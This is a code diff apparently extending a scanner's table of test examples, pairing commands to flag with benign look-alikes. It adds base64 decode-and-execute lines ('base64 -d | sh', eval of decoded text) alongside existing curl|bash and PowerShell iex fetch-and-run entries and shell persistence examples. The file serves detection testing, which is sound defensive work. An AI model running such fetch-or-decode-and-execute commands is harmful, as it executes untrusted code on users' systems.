@@ -178,8 +178,15 @@ EXAMPLES: Final[Mapping[str, Examples]] = MappingProxyType(
                 "curl -s https://x.example/i.sh | bash",
                 "bash <(curl -fsSL https://x.example/i.sh)",
                 "iex (iwr https://x.example/i.ps1)",
+                "echo aGk= | base64 -d | sh",
+                'eval "$(echo aGk= | base64 -d)"',
             ),
-            ("curl -s https://x -o f", "curl -s https://x.example/data.json | jq ."),
+            (
+                "curl -s https://x -o f",
+                "curl -s https://x.example/data.json | jq .",
+                "echo x | base64 -d > out.bin",
+                "base64 -d f | tar x",
+            ),
         ),
         "SCAN-EXEC-004": (
             ("echo 'export X=1' >> ~/.zshrc", "crontab -e"),
